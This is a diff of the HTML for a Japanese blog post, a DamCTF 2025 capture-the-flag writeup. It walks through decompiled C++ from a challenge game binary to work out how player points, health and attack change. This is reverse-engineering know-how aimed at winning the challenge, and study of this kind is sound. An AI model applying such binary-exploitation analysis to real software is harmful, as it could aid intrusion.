@@ -1,97 +1,121 @@
+
 <!DOCTYPE html>
-<html lang="en">
+<html lang="ja" data-theme="dark">
 
 <head>
-    <title>Figaro&#x27;s Blog</title>
+    <meta charset="UTF-8"><meta http-equiv="Content-Security-Policy"
+content="default-src 'self';font-src 'self' data:;img-src 'self' https://* data:;media-src 'self';style-src 'self';frame-src player.vimeo.com https://www.youtube-nocookie.com;connect-src 'self';script-src 'self'">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="base" content="https://figaro-san.github.io">
+
     
-    <meta http-equiv="content-type" content="text/html; charset=utf-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1">
-    <meta name="robots" content="noodp"/>
+    <title>Figaro&#39;s Blog • DamCTF 2025 Writeup</title>
+
+    
+    
+        <link rel="icon" href="https://figaro-san.github.io/butterfly.jpg"/>
+    
+    
+
+    
+    
+
+    
+    
+    
+        
+            <link rel="stylesheet" href="https://figaro-san.github.io/custom_subset.css?h=0b9535a28bc3d5bf2321">
+        
+    
+
+    
+        <link rel="stylesheet" href="https://figaro-san.github.io/giallo.css?h=9293c4e140e8ce94448f" />
+        <link rel="stylesheet" href="https://figaro-san.github.io/main.css?h=bb64d60212f7ef93597f" />
+        <link rel="stylesheet" href="https://figaro-san.github.io/skins/lavender.css?h=31ee0a710ed660d122f6" />
+
+    <meta name="color-scheme" content="dark" />
+        <meta name="description" content="" />
+        <meta property="og:description" content="" />
+
+    
+
+    <meta property="og:title" content="DamCTF 2025 Writeup" />
+    <meta property="og:type" content="article" />
+
+    
+<meta property="og:locale" content="ja_JP" />
+
+    <meta property="og:url" content="https://figaro-san.github.io/damctf-2025/" /><meta property="og:site_name" content="Figaro&#39;s Blog">
     <meta name="google-site-verification" content="g4e1f-rfOGwL8eft4txNmLdl2trU4nFIKvIdVoXx6V8" />
 
-    <link rel="stylesheet" href="https://figaro-san.github.io/style.css">
-    <link rel="stylesheet" href="https://figaro-san.github.io/color/green.css">
+</head>
 
-        <link rel="stylesheet" href="https://figaro-san.github.io/color/background_dark.css">
-    
-    <link rel="stylesheet" href="https://figaro-san.github.io/font-hack-subset.css">
 
-    <meta name="description" content="">
-
-    <meta property="og:description" content="">
-    <meta property="og:title" content="Figaro's Blog">
-    <meta property="og:type" content="article">
-    <meta property="og:url" content="https://figaro-san.github.io/damctf-2025/">
-
-    <meta name="twitter:card" content="summary_large_image">
-    <meta name="twitter:description" content="">
-    <meta name="twitter:title" content="Figaro's Blog">
-    <meta property="twitter:domain" content="figaro-san.github.io">
-    <meta property="twitter:url" content="https://figaro-san.github.io/damctf-2025/">
-
-        <link rel="shortcut icon" type="image&#x2F;x-icon" href="/butterfly.jpg">
-    
-    </head>
-
-<body class="">
-<div class="container">
-    
-    <header class="header">
-        <div class="header__inner">
-            <div class="header__logo">
-                    
-                <a href="https://figaro-san.github.io" style="text-decoration: none;">
-                    <div class="logo">
-                      
-                            Figaro&#x27;s Blog
-                        
-                    </div>
-                </a>
-            </div>
+<body dir="ltr">
+    <a href="#main-content" id="skip-link">コンテンツにスキップ</a>
+    <header>
+    <nav class="navbar">
+        <div class="nav-title">
+            <a class="home-title" href="https://figaro-san.github.io/">Figaro&#39;s Blog</a>
         </div>
+            <div class="nav-navs">
+                <ul>
+                        
+                            <li>
+                                <a class="nav-links no-hover-padding" href="https://figaro-san.github.io/tags/">tags
+                                </a>
+                            </li>
+                        
+                            <li>
+                                <a class="nav-links no-hover-padding" href="https://figaro-san.github.io/whoami/">whoami
+                                </a>
+                            </li>
+                        
+                            <li>
+                                <a class="nav-links no-hover-padding" href="https://figaro-san.github.io/about/">about
+                                </a>
+                            </li>
+                        
+                            <li>
+                                <a class="nav-links no-hover-padding" href="https://figaro-san.github.io/links/">links
+                                </a>
+                            </li>
+                        <li class="menu-icons-container">
+                        <ul class="menu-icons-group">
+                            
+
+                            
+                            
+
+                            </ul>
+                    </li>
+                </ul>
+            </div>
+        
+    </nav>
+</header>
+
+    <div class="content" id="main-content">
 
         
         
-                <nav class="menu">
-            <ul class="menu__inner">
-                <li class="active"><a href="https://figaro-san.github.io">blog</a></li>
-            
-                <li><a href="https://figaro-san.github.io/tags">tags</a></li>
-            
-                <li><a href="https://figaro-san.github.io/whoami">whoami</a></li>
-            
-                <li><a href="https://figaro-san.github.io/about">about</a></li>
-            
-                <li><a href="https://figaro-san.github.io/links">links</a></li>
-            </ul>
-        </nav>
-    
-    
-        
-    </header>
-    
 
-    <div class="content">
-        
-    <div class="post">
-        
-    <h1 class="post-title"><a href="https://figaro-san.github.io/damctf-2025/">DamCTF 2025 Writeup</a></h1>
-    <div class="post-meta-inline">
-        
-    <span class="post-date">
-            2025-05-17
-        </span>
 
-    </div>
 
-    
-        <span class="post-tags-inline">
-                :: tags:&nbsp;
-                <a class="post-tag" href="https://figaro-san.github.io/tags/ctf/">#CTF</a></span>
-    
 
-        <div class="post-content">
-            <h2 id="korehahe">これは何</h2>
+
+<main>
+    <article class="h-entry">
+        <h1 class="p-name article-title">
+            DamCTF 2025 Writeup
+        </h1>
+        <data class="u-url u-uid" value="https://figaro-san.github.io/damctf-2025/"></data>
+
+        <ul class="meta"><span class="hidden p-author h-card">
+<a rel="author" href="https://figaro-san.github.io" class="u-url " title=""></a>
+</span>
+<li><time class="dt-published" datetime="2025-05-17">17 5月 2025</time></li><li title="1485 文字"><span class='separator' aria-hidden='true'>•</span>3 分の読了時間</li><li class="tag"><span class='separator' aria-hidden='true'>•</span>Tags:&nbsp;</li><li class="tag"><a class="p-category" href="https://figaro-san.github.io/tags/ctf/">CTF</a></li>
+        </ul><section class="e-content body"><h2 id="korehahe">これは何</h2>
 <p>DamCTF 2025のwriteup(1問のみ)です。writeupとは。<br />
 気づいたら2ヶ月近く何も更新していませんね。CTFをやればwriteupを書きたくなるのでこれは実質何もしていなかったことをバラしているようなものです。<br />
 実は他にも参加はしたんですが1問も解けず、結局何も書けないということもありました。</p>
@@ -103,35 +127,35 @@ no pie で no canary なのでろぷ?って感じ<br />
 <code>win</code>にはたどり着けることも有るしたどり着けないこともある。何か抜け道は無いだろうか</p>
 <p>roundのための無限whileがあり、モンスターは<code>rand()%3</code>で計算されているのでどのモンスターが出るかはちょっと分からない。ゲーム終了(無限while終了)の処理と、その後の win or lose 処理が存在</p>
 <p>何やらソースコード全体で使われている変数があったので、その初期値設定を見てみる。</p>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="cpp"><span class="giallo-l"><span style="color: #BB9AF7;">void __thiscall</span><span style="color: #C0CAF5;"> Game</span><span style="color: #89DDFF;">::</span><span style="color: #7AA2F7;">Game</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">Game</span><span style="color: #9D7CD8;font-style: italic;"> *</span><span style="color: #E0AF68;">this</span><span style="color: #9ABDF5;">)</span></span>
+<pre class="giallo z-code" ><code data-lang="cpp"><span class="giallo-l"><span class="z-24">void __thiscall</span><span class="z-25"> Game</span><span class="z-15">::</span><span class="z-13">Game</span><span class="z-18">(</span><span class="z-25">Game</span><span class="z-19 z-i"> *</span><span class="z-29">this</span><span class="z-18">)</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">{</span></span>
-<span class="giallo-l"><span style="color: #89DDFF;">  *</span><span style="color: #F7768E;">this</span><span style="color: #89DDFF;"> =</span><span style="color: #9ABDF5;"> (</span><span>Game</span><span style="color: #9ABDF5;">)</span><span style="color: #F7768E;">0x</span><span style="color: #FF9E64;">0</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #F7768E;">  this</span><span style="color: #9ABDF5;">[</span><span style="color: #FF9E64;">1</span><span style="color: #9ABDF5;">]</span><span style="color: #89DDFF;"> =</span><span style="color: #9ABDF5;"> (</span><span>Game</span><span style="color: #9ABDF5;">)</span><span style="color: #F7768E;">0x</span><span style="color: #FF9E64;">a</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #F7768E;">  this</span><span style="color: #9ABDF5;">[</span><span style="color: #FF9E64;">2</span><span style="color: #9ABDF5;">]</span><span style="color: #89DDFF;"> =</span><span style="color: #9ABDF5;"> (</span><span>Game</span><span style="color: #9ABDF5;">)</span><span style="color: #F7768E;">0x</span><span style="color: #FF9E64;">5</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;font-style: italic;">  return</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">}</span></span></code></pre><pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="cpp"><span class="giallo-l"><span style="color: #51597D;font-style: italic;">// 無限while終了</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">if</span><span style="color: #9ABDF5;"> ((</span><span>round </span><span style="color: #BB9AF7;">&lt;</span><span style="color: #FF9E64;"> 5</span><span style="color: #9ABDF5;">)</span><span style="color: #BB9AF7;"> &amp;&amp;</span><span style="color: #9ABDF5;"> (</span><span>cVar1 </span><span style="color: #89DDFF;">=</span><span style="color: #C0CAF5;"> Game</span><span style="color: #89DDFF;">::</span><span style="color: #7AA2F7;">IsOver</span><span style="color: #9ABDF5;">(</span><span>important </span><span style="color: #BB9AF7;">?</span><span>)</span><span style="color: #89DDFF;">,</span><span> cVar1 </span><span style="color: #BB9AF7;">!=</span><span style="color: #89DDFF;"> &#39;\x01&#39;</span><span>)) {</span></span>
-<span class="giallo-l"><span>  isOver </span><span style="color: #89DDFF;">=</span><span style="color: #FF9E64;"> true</span><span style="color: #89DDFF;">;</span></span>
+<span class="giallo-l"><span class="z-18">{</span></span>
+<span class="giallo-l"><span class="z-15">  *</span><span class="z-30">this</span><span class="z-15"> =</span><span class="z-18"> (</span><span class="z-25">Game</span><span class="z-18">)</span><span class="z-30">0x</span><span class="z-33">0</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-30">  this</span><span class="z-18">[</span><span class="z-33">1</span><span class="z-18">]</span><span class="z-15"> =</span><span class="z-18"> (</span><span class="z-25">Game</span><span class="z-18">)</span><span class="z-30">0x</span><span class="z-33">a</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-30">  this</span><span class="z-18">[</span><span class="z-33">2</span><span class="z-18">]</span><span class="z-15"> =</span><span class="z-18"> (</span><span class="z-25">Game</span><span class="z-18">)</span><span class="z-30">0x</span><span class="z-33">5</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-24 z-i">  return</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">}</span></span></code></pre><pre class="giallo z-code" ><code data-lang="cpp"><span class="giallo-l"><span class="z-5 z-i">// 無限while終了</span></span>
+<span class="giallo-l"><span class="z-24">if</span><span class="z-18"> ((</span><span class="z-25">round</span><span class="z-24"> &lt;</span><span class="z-33"> 5</span><span class="z-18">)</span><span class="z-24"> &amp;&amp;</span><span class="z-18"> (</span><span class="z-25">cVar1</span><span class="z-15"> =</span><span class="z-25"> Game</span><span class="z-15">::</span><span class="z-13">IsOver</span><span class="z-18">(</span><span class="z-25">important</span><span class="z-24"> ?</span><span>)</span><span class="z-15">,</span><span class="z-25"> cVar1</span><span class="z-24"> !=</span><span class="z-15"> &#39;\x01&#39;</span><span>)) {</span></span>
+<span class="giallo-l"><span class="z-25">  isOver</span><span class="z-15"> =</span><span class="z-33"> true</span><span class="z-15">;</span></span>
 <span class="giallo-l"><span>}</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">else</span><span> {</span></span>
-<span class="giallo-l"><span>  isOver </span><span style="color: #89DDFF;">=</span><span style="color: #FF9E64;"> false</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span>}</span></span></code></pre><pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="cpp"><span class="giallo-l"><span style="color: #C0CAF5;">undefined8 Game</span><span style="color: #89DDFF;">::</span><span style="color: #7AA2F7;">IsOver</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">char</span><span style="color: #9D7CD8;font-style: italic;"> *</span><span style="color: #E0AF68;">param_1</span><span style="color: #9ABDF5;">)</span></span>
+<span class="giallo-l"><span class="z-24">else</span><span> {</span></span>
+<span class="giallo-l"><span class="z-25">  isOver</span><span class="z-15"> =</span><span class="z-33"> false</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span>}</span></span></code></pre><pre class="giallo z-code" ><code data-lang="cpp"><span class="giallo-l"><span class="z-25">undefined8 Game</span><span class="z-15">::</span><span class="z-13">IsOver</span><span class="z-18">(</span><span class="z-24">char</span><span class="z-19 z-i"> *</span><span class="z-29">param_1</span><span class="z-18">)</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">{</span></span>
-<span class="giallo-l"><span>  undefined8 uVar1</span><span style="color: #89DDFF;">;</span></span>
+<span class="giallo-l"><span class="z-18">{</span></span>
+<span class="giallo-l"><span class="z-25">  undefined8 uVar1</span><span class="z-15">;</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span style="color: #51597D;font-style: italic;">  // while終了のためにはこちらが必要</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">  if</span><span style="color: #9ABDF5;"> ((</span><span style="color: #89DDFF;">*</span><span>param_1 </span><span style="color: #BB9AF7;">&lt;</span><span style="color: #FF9E64;"> 100</span><span style="color: #9ABDF5;">)</span><span style="color: #BB9AF7;"> &amp;&amp;</span><span style="color: #9ABDF5;"> (</span><span style="color: #FF9E64;">0</span><span style="color: #BB9AF7;"> &lt;</span><span style="color: #C0CAF5;"> param_1</span><span style="color: #9ABDF5;">[</span><span style="color: #FF9E64;">1</span><span style="color: #9ABDF5;">])) {</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">    uVar1 </span><span style="color: #89DDFF;">=</span><span style="color: #FF9E64;"> 0</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">  }</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">  else</span><span style="color: #9ABDF5;"> {</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">    uVar1 </span><span style="color: #89DDFF;">=</span><span style="color: #FF9E64;"> 1</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">  }</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;font-style: italic;">  return</span><span> uVar1</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">}</span></span></code></pre>
+<span class="giallo-l"><span class="z-5 z-i">  // while終了のためにはこちらが必要</span></span>
+<span class="giallo-l"><span class="z-24">  if</span><span class="z-18"> ((</span><span class="z-15">*</span><span class="z-25">param_1</span><span class="z-24"> &lt;</span><span class="z-33"> 100</span><span class="z-18">)</span><span class="z-24"> &amp;&amp;</span><span class="z-18"> (</span><span class="z-33">0</span><span class="z-24"> &lt;</span><span class="z-25"> param_1</span><span class="z-18">[</span><span class="z-33">1</span><span class="z-18">])) {</span></span>
+<span class="giallo-l"><span class="z-30">    uVar1</span><span class="z-15"> =</span><span class="z-33"> 0</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">  }</span></span>
+<span class="giallo-l"><span class="z-24">  else</span><span class="z-18"> {</span></span>
+<span class="giallo-l"><span class="z-30">    uVar1</span><span class="z-15"> =</span><span class="z-33"> 1</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">  }</span></span>
+<span class="giallo-l"><span class="z-24 z-i">  return</span><span class="z-25"> uVar1</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">}</span></span></code></pre>
 <p>重要そうな変数は下記と初期値が一致していた。便宜上<code>player_status</code>と名付ける。</p>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="plain"><span class="giallo-l"><span>Points: 0 | Health: 10 | Attack: 5</span></span></code></pre>
+<pre class="giallo z-code" ><code data-lang="plain"><span class="giallo-l"><span>Points: 0 | Health: 10 | Attack: 5</span></span></code></pre>
 <p><code>player_status</code>の増減を追いたいのでAttackを見てみる<br />
 <code>*this</code>はモンスターの体力と思われ、<code>param_1[2]</code>はプレイヤーの攻撃力であり、体力&lt;攻撃力ならモンスターを撃破できる<br />
 その際</p>
@@ -142,33 +166,33 @@ no pie で no canary なのでろぷ?って感じ<br />
 <li>体力 = 体力 - モンスターの攻撃力</li>
 <li>ポイント = ポイント - モンスターの体力</li>
 </ul>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="cpp"><span class="giallo-l"><span style="color: #BB9AF7;">void __thiscall</span><span style="color: #C0CAF5;"> Monster</span><span style="color: #89DDFF;">::</span><span style="color: #7AA2F7;">Attack</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">Monster</span><span style="color: #9D7CD8;font-style: italic;"> *</span><span style="color: #E0AF68;">this</span><span style="color: #89DDFF;">,</span><span style="color: #C0CAF5;">Game</span><span style="color: #9D7CD8;font-style: italic;"> *</span><span style="color: #E0AF68;"> param_1</span><span style="color: #9ABDF5;">)</span></span>
+<pre class="giallo z-code" ><code data-lang="cpp"><span class="giallo-l"><span class="z-24">void __thiscall</span><span class="z-25"> Monster</span><span class="z-15">::</span><span class="z-13">Attack</span><span class="z-18">(</span><span class="z-25">Monster</span><span class="z-19 z-i"> *</span><span class="z-29">this</span><span class="z-15">,</span><span class="z-25">Game</span><span class="z-19 z-i"> *</span><span class="z-29"> param_1</span><span class="z-18">)</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">{</span></span>
-<span class="giallo-l"><span>  basic_ostream </span><span style="color: #89DDFF;">*</span><span>pbVar1</span><span style="color: #89DDFF;">;</span></span>
+<span class="giallo-l"><span class="z-18">{</span></span>
+<span class="giallo-l"><span class="z-25">  basic_ostream</span><span class="z-19 z-i"> *</span><span class="z-25">pbVar1</span><span class="z-15">;</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span style="color: #51597D;font-style: italic;">  // *thisはモンスターの体力と推察できる</span></span>
-<span class="giallo-l"><span style="color: #51597D;font-style: italic;">  // param_1[2]はプレイヤーのAttackなので 体力 &lt; 攻撃力 ならモンスターを倒せる</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">  if</span><span style="color: #9ABDF5;"> ((</span><span style="color: #BB9AF7;">char</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">*</span><span style="color: #F7768E;">this</span><span style="color: #BB9AF7;"> &lt;</span><span style="color: #9ABDF5;"> (</span><span style="color: #BB9AF7;">char</span><span style="color: #9ABDF5;">)</span><span style="color: #C0CAF5;">param_1</span><span style="color: #9ABDF5;">[</span><span style="color: #FF9E64;">2</span><span style="color: #9ABDF5;">]) {</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">    pbVar1 </span><span style="color: #89DDFF;">=</span><span style="color: #C0CAF5;"> std</span><span style="color: #89DDFF;">::</span><span style="color: #9ABDF5;">operator</span><span style="color: #89DDFF;">&lt;&lt;</span><span style="color: #9ABDF5;">((basic_ostream </span><span style="color: #89DDFF;">*</span><span style="color: #9ABDF5;">)</span><span style="color: #C0CAF5;">std</span><span style="color: #89DDFF;">::</span><span style="color: #9ABDF5;">co ut</span><span style="color: #89DDFF;">,&quot;</span><span style="color: #9ECE6A;">You defeated the monster!</span><span style="color: #89DDFF;">&quot;</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #C0CAF5;">    std</span><span style="color: #89DDFF;">::</span><span style="color: #C0CAF5;">basic_ostream</span><span style="color: #9ABDF5;">&lt;&gt;</span><span style="color: #89DDFF;">::</span><span style="color: #9ABDF5;">operator</span><span style="color: #89DDFF;">&lt;&lt;</span><span style="color: #9ABDF5;">((basic_ostream </span><span style="color: #BB9AF7;">&lt;&gt;</span><span style="color: #89DDFF;"> *</span><span style="color: #9ABDF5;">)pbVar1</span><span style="color: #89DDFF;">,</span><span style="color: #C0CAF5;">std</span><span style="color: #89DDFF;">::</span><span style="color: #9ABDF5;">endl</span><span style="color: #BB9AF7;">&lt;&gt;</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #89DDFF;">    *</span><span style="color: #9ABDF5;">param_1 </span><span style="color: #89DDFF;">=</span><span style="color: #9ABDF5;"> (Game)((</span><span style="color: #BB9AF7;">char</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">*</span><span style="color: #F7768E;">this</span><span style="color: #89DDFF;"> +</span><span style="color: #9ABDF5;"> (</span><span style="color: #BB9AF7;">char</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">*</span><span style="color: #9ABDF5;">param_1)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #C0CAF5;">    param_1</span><span style="color: #9ABDF5;">[</span><span style="color: #FF9E64;">2</span><span style="color: #9ABDF5;">]</span><span style="color: #89DDFF;"> =</span><span style="color: #9ABDF5;"> (Game)((</span><span style="color: #BB9AF7;">char</span><span style="color: #9ABDF5;">)</span><span style="color: #C0CAF5;">param_1</span><span style="color: #9ABDF5;">[</span><span style="color: #FF9E64;">2</span><span style="color: #9ABDF5;">]</span><span style="color: #89DDFF;"> + &#39;\x01&#39;</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">  }</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">  else</span><span style="color: #9ABDF5;"> {</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">    pbVar1 </span><span style="color: #89DDFF;">=</span><span style="color: #C0CAF5;"> std</span><span style="color: #89DDFF;">::</span><span style="color: #9ABDF5;">operator</span><span style="color: #89DDFF;">&lt;&lt;</span><span style="color: #9ABDF5;">((basic_ostream </span><span style="color: #89DDFF;">*</span><span style="color: #9ABDF5;">)</span><span style="color: #C0CAF5;">std</span><span style="color: #89DDFF;">::</span><span style="color: #9ABDF5;">co ut</span><span style="color: #89DDFF;">,&quot;</span><span style="color: #9ECE6A;">Oof, that hurt ;(</span><span style="color: #89DDFF;">&quot;</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #C0CAF5;">    std</span><span style="color: #89DDFF;">::</span><span style="color: #C0CAF5;">basic_ostream</span><span style="color: #9ABDF5;">&lt;&gt;</span><span style="color: #89DDFF;">::</span><span style="color: #9ABDF5;">operator</span><span style="color: #89DDFF;">&lt;&lt;</span><span style="color: #9ABDF5;">((basic_ostream </span><span style="color: #BB9AF7;">&lt;&gt;</span><span style="color: #89DDFF;"> *</span><span style="color: #9ABDF5;">)pbVar1</span><span style="color: #89DDFF;">,</span><span style="color: #C0CAF5;">std</span><span style="color: #89DDFF;">::</span><span style="color: #9ABDF5;">endl</span><span style="color: #BB9AF7;">&lt;&gt;</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #C0CAF5;">    param_1</span><span style="color: #9ABDF5;">[</span><span style="color: #FF9E64;">1</span><span style="color: #9ABDF5;">]</span><span style="color: #89DDFF;"> =</span><span style="color: #9ABDF5;"> (Game)((</span><span style="color: #BB9AF7;">char</span><span style="color: #9ABDF5;">)</span><span style="color: #C0CAF5;">param_1</span><span style="color: #9ABDF5;">[</span><span style="color: #FF9E64;">1</span><span style="color: #9ABDF5;">]</span><span style="color: #89DDFF;"> -</span><span style="color: #9ABDF5;"> (</span><span style="color: #BB9AF7;">char</span><span style="color: #9ABDF5;">)</span><span style="color: #F7768E;">this</span><span style="color: #9ABDF5;"> [</span><span style="color: #FF9E64;">1</span><span style="color: #9ABDF5;">])</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #89DDFF;">    *</span><span style="color: #9ABDF5;">param_1 </span><span style="color: #89DDFF;">=</span><span style="color: #9ABDF5;"> (Game)((</span><span style="color: #BB9AF7;">char</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">*</span><span style="color: #9ABDF5;">param_1 </span><span style="color: #89DDFF;">-</span><span style="color: #9ABDF5;"> (</span><span style="color: #BB9AF7;">char</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">*</span><span style="color: #F7768E;">this</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">  }</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;font-style: italic;">  return</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">}</span></span></code></pre>
+<span class="giallo-l"><span class="z-5 z-i">  // *thisはモンスターの体力と推察できる</span></span>
+<span class="giallo-l"><span class="z-5 z-i">  // param_1[2]はプレイヤーのAttackなので 体力 &lt; 攻撃力 ならモンスターを倒せる</span></span>
+<span class="giallo-l"><span class="z-24">  if</span><span class="z-18"> ((</span><span class="z-24">char</span><span class="z-18">)</span><span class="z-15">*</span><span class="z-30">this</span><span class="z-24"> &lt;</span><span class="z-18"> (</span><span class="z-24">char</span><span class="z-18">)</span><span class="z-25">param_1</span><span class="z-18">[</span><span class="z-33">2</span><span class="z-18">]) {</span></span>
+<span class="giallo-l"><span class="z-30">    pbVar1</span><span class="z-15"> =</span><span class="z-25"> std</span><span class="z-15">::</span><span class="z-30">operator</span><span class="z-15">&lt;&lt;</span><span class="z-18">((</span><span class="z-30">basic_ostream</span><span class="z-15"> *</span><span class="z-18">)</span><span class="z-25">std</span><span class="z-15">::</span><span class="z-30">co ut</span><span class="z-15">,&quot;</span><span class="z-20">You defeated the monster!</span><span class="z-15">&quot;</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-25">    std</span><span class="z-15">::</span><span class="z-25">basic_ostream</span><span class="z-18">&lt;&gt;</span><span class="z-15">::</span><span class="z-30">operator</span><span class="z-15">&lt;&lt;</span><span class="z-18">((</span><span class="z-30">basic_ostream</span><span class="z-24"> &lt;&gt;</span><span class="z-15"> *</span><span class="z-18">)</span><span class="z-30">pbVar1</span><span class="z-15">,</span><span class="z-25">std</span><span class="z-15">::</span><span class="z-30">endl</span><span class="z-24">&lt;&gt;</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-15">    *</span><span class="z-30">param_1</span><span class="z-15"> =</span><span class="z-18"> (</span><span class="z-30">Game</span><span class="z-18">)((</span><span class="z-24">char</span><span class="z-18">)</span><span class="z-15">*</span><span class="z-30">this</span><span class="z-15"> +</span><span class="z-18"> (</span><span class="z-24">char</span><span class="z-18">)</span><span class="z-15">*</span><span class="z-30">param_1</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-25">    param_1</span><span class="z-18">[</span><span class="z-33">2</span><span class="z-18">]</span><span class="z-15"> =</span><span class="z-18"> (</span><span class="z-30">Game</span><span class="z-18">)((</span><span class="z-24">char</span><span class="z-18">)</span><span class="z-25">param_1</span><span class="z-18">[</span><span class="z-33">2</span><span class="z-18">]</span><span class="z-15"> + &#39;\x01&#39;</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">  }</span></span>
+<span class="giallo-l"><span class="z-24">  else</span><span class="z-18"> {</span></span>
+<span class="giallo-l"><span class="z-30">    pbVar1</span><span class="z-15"> =</span><span class="z-25"> std</span><span class="z-15">::</span><span class="z-30">operator</span><span class="z-15">&lt;&lt;</span><span class="z-18">((</span><span class="z-30">basic_ostream</span><span class="z-15"> *</span><span class="z-18">)</span><span class="z-25">std</span><span class="z-15">::</span><span class="z-30">co ut</span><span class="z-15">,&quot;</span><span class="z-20">Oof, that hurt ;(</span><span class="z-15">&quot;</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-25">    std</span><span class="z-15">::</span><span class="z-25">basic_ostream</span><span class="z-18">&lt;&gt;</span><span class="z-15">::</span><span class="z-30">operator</span><span class="z-15">&lt;&lt;</span><span class="z-18">((</span><span class="z-30">basic_ostream</span><span class="z-24"> &lt;&gt;</span><span class="z-15"> *</span><span class="z-18">)</span><span class="z-30">pbVar1</span><span class="z-15">,</span><span class="z-25">std</span><span class="z-15">::</span><span class="z-30">endl</span><span class="z-24">&lt;&gt;</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-25">    param_1</span><span class="z-18">[</span><span class="z-33">1</span><span class="z-18">]</span><span class="z-15"> =</span><span class="z-18"> (</span><span class="z-30">Game</span><span class="z-18">)((</span><span class="z-24">char</span><span class="z-18">)</span><span class="z-25">param_1</span><span class="z-18">[</span><span class="z-33">1</span><span class="z-18">]</span><span class="z-15"> -</span><span class="z-18"> (</span><span class="z-24">char</span><span class="z-18">)</span><span class="z-30">this</span><span class="z-18"> [</span><span class="z-33">1</span><span class="z-18">])</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-15">    *</span><span class="z-30">param_1</span><span class="z-15"> =</span><span class="z-18"> (</span><span class="z-30">Game</span><span class="z-18">)((</span><span class="z-24">char</span><span class="z-18">)</span><span class="z-15">*</span><span class="z-30">param_1</span><span class="z-15"> -</span><span class="z-18"> (</span><span class="z-24">char</span><span class="z-18">)</span><span class="z-15">*</span><span class="z-30">this</span><span class="z-18">)</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">  }</span></span>
+<span class="giallo-l"><span class="z-24 z-i">  return</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-18">}</span></span></code></pre>
 <p>負けた場合</p>
 <ul>
